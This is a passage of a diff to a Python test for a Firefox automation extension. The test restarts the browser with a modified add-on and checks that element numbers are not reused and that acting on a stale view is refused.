+	return f"{now[0]} alive of {now[1]}"
+
+
 def test_restarted():
 	"""Firefox ends and is started again, with an add-on that has changed meanwhile, its number being the same."""
+	old = go("/both.html")
+	old_view = old["view"]
 	process = os.readlink(run_dir + "/profile/lock").split("+")[1]
 	windows = lambda: [w["window"] for w in app.do("windows")["windows"] if w["list"]]
 	for window in windows():
@@ -479,10 +1083,17 @@ def test_restarted():
 	until("Firefox to end", lambda: not windows())
 	until("its process to end", lambda: [child.poll() for child in children] and not os.path.exists("/proc/" + process), 60)
 	file = extensions + "/tw-agent@tw.xpi"
-	with zipfile.ZipFile(file) as old:
-		parts = {name: old.read(name) for name in old.namelist()}
+	with zipfile.ZipFile(file) as was:
+		parts = {name: was.read(name) for name in was.namelist()}
 	with zipfile.ZipFile(file, "w") as new:
 		for name, text in parts.items():
 			new.writestr(name, text.replace(b'"heading "', b'"headline "'))
 	lines = go("/form.html")["lines"]
 	assert any(line.startswith("headline") for line in lines), lines
+	# What was seen before means nothing now, and no number stands for two things.
+	assert min(int(line.split()[0]) for line in lines if line[0].isdigit()) > max(int(line.split()[0]) for line in old["lines"] if line[0].isdigit()), lines
+	try:
+		app.do("act", view=old_view, steps=[["key", "a"]])
+		raise AssertionError("an old view was good")
+	except Refused as error:
+		assert "look again" in str(error), error
